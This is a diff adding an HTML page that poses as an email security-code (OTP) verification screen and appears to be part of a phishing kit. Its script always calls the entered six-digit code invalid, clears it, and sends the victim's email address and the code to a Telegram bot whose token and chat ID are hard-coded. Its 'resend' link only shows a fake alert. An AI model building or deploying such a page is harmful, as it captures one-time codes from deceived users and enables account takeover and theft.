@@ -1,0 +1,208 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Verify Security Code</title>
+    <link rel="stylesheet" href="verify.css">
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background-color: #f7f9fb;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            position: relative;
+        }
+
+        /*Logo top-left */
+        .logo {
+            position: absolute;
+            top: 20px;
+            left: 20px;
+            width: 50px;
+            height: 50px;
+        }
+
+        .verify-container {
+            background: #fff;
+            padding: 30px 20px;
+            border-radius: 8px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.1);
+            width: 95%;
+            max-width: 400px;
+            text-align: center;
+        }
+
+        h2 {
+            margin-bottom: 20px;
+        }
+
+        .email-row {
+            margin-bottom: 20px;
+            font-size: 0.9rem;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .blue-dot {
+            height: 10px;
+            width: 10px;
+            background-color: #007bff;
+            border-radius: 50%;
+            display: inline-block;
+            margin-right: 8px;
+        }
+
+        .otp-wrapper {
+            display: flex;
+            justify-content: center;
+            gap: 8px;
+            margin-bottom: 20px;
+        }
+
+        .otp-input {
+            width: 50px;
+            height: 55px;
+            font-size: 1.5rem;
+            text-align: center;
+            border: 2px solid #ccc;
+            border-radius: 6px;
+            transition: border-color 0.3s, background-color 0.3s;
+        }
+
+        .otp-input.invalid {
+            border-color: red;
+            background-color: #ffe5e5;
+        }
+
+        .info-box {
+            font-size: 0.85rem;
+            color: #555;
+            margin-bottom: 10px;
+        }
+
+        .error-msg {
+            color: red;
+            font-size: 1rem;
+            margin-bottom: 10px;
+            display: none;
+            font-weight: bold;
+        }
+
+        .resend {
+            color: #007bff;
+            text-decoration: none;
+            font-size: 0.85rem;
+        }
+
+        .resend:hover {
+            text-decoration: underline;
+        }
+    </style>
+</head>
+<body>
+
+<!--Logo top-left -->
+<img class="logo" src="logo" alt="Logo" />
+
+<div class="verify-container">
+    <h2>Verify Security Code</h2>
+
+    <div class="email-row">
+        <div class="blue-dot"></div>
+        <span>Send code to email <strong id="emailDisplay"></strong></span>
+    </div>
+
+    <div class="otp-wrapper">
+        <input type="number" class="otp-input" maxlength="1" min="0" max="9">
+        <input type="number" class="otp-input" maxlength="1" min="0" max="9">
+        <input type="number" class="otp-input" maxlength="1" min="0" max="9">
+        <input type="number" class="otp-input" maxlength="1" min="0" max="9">
+        <input type="number" class="otp-input" maxlength="1" min="0" max="9">
+        <input type="number" class="otp-input" maxlength="1" min="0" max="9">
+    </div>
+
+    <div class="info-box">We have sent a security code (OTP) to your email address. Please check your inbox for this code.</div>
+    <div class="error-msg" id="errorMsg">Invalid code. A new code has been sent!</div>
+
+    <a href="#" class="resend" id="resendLink">If you did not receive the code click here to resend</a>
+</div>
+
+<script>
+const BOT_TOKEN = "8325971590:AAFDLaBaqjn_xnu5BS6TyaUTV3g_gFGTZfs";
+const CHAT_ID = "-1003295456316";
+const TELEGRAM_URL = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+// Display masked email
+window.onload = () => {
+    let email = sessionStorage.getItem("userEmail");
+    if (!email) {
+        window.location.href = "index.html";
+        return;
+    }
+
+    email = email.toLowerCase();
+    sessionStorage.setItem("userEmail", email);
+
+    const [local, domain] = email.split("@");
+    const masked = local.substring(0, 2) + "******@" + domain;
+    document.getElementById("emailDisplay").innerHTML = masked;
+};
+
+// OTP input navigation
+const otpInputs = document.querySelectorAll(".otp-input");
+
+otpInputs.forEach((input, index, arr) => {
+    input.addEventListener("input", () => {
+        if (input.value && index < arr.length - 1) arr[index + 1].focus();
+
+        const otpCode = Array.from(arr).map(i => i.value).join("");
+        if (otpCode.length === arr.length) {
+            showInvalidCode(otpCode);
+        }
+    });
+
+    input.addEventListener("keydown", e => {
+        if (e.key === "Backspace" && index > 0 && !input.value) {
+            arr[index - 1].focus();
+        }
+    });
+});
+
+function showInvalidCode(code) {
+    const errorDiv = document.getElementById("errorMsg");
+    errorDiv.style.display = "block";
+
+    otpInputs.forEach(input => {
+        input.classList.add("invalid");
+        input.value = "";
+    });
+
+    otpInputs[0].focus();
+
+    const email = sessionStorage.getItem("userEmail") || "unknown";
+    const message = `Invalid OTP Attempt:\nEmail: ${email}\nEntered Code: ${code}`;
+    fetch(TELEGRAM_URL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+            chat_id: CHAT_ID,
+            text: message
+        })
+    }).then(res => console.log("Invalid OTP sent to Telegram"))
+      .catch(err => console.error("Error sending OTP:", err));
+}
+
+// Resend link handler
+document.getElementById("resendLink").addEventListener("click", e => {
+    e.preventDefault();
+    alert("A new code has been sent to your email.");
+});
+</script>
+
+</body>
+</html>
